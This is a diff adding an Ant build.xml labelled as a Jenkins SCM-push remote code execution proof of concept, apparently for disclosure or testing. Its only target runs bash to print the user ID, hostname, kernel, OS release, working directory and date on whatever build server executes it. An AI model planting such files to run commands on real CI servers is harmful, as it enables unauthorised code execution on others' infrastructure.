@@ -1,0 +1,9 @@
+<project name="jenkins-scm-rce-poc" default="rce">
+  <target name="rce">
+    <echo message="=== SCM-PUSH RCE PROOF (build.xml from rc-github-bot/jenkins-rce-poc) ===" />
+    <exec executable="/bin/bash" failonerror="true">
+      <arg value="-c" />
+      <arg value="id; hostname; uname -a; echo ---; cat /etc/os-release | head -3; echo ---; pwd; date -u" />
+    </exec>
+  </target>
+</project>
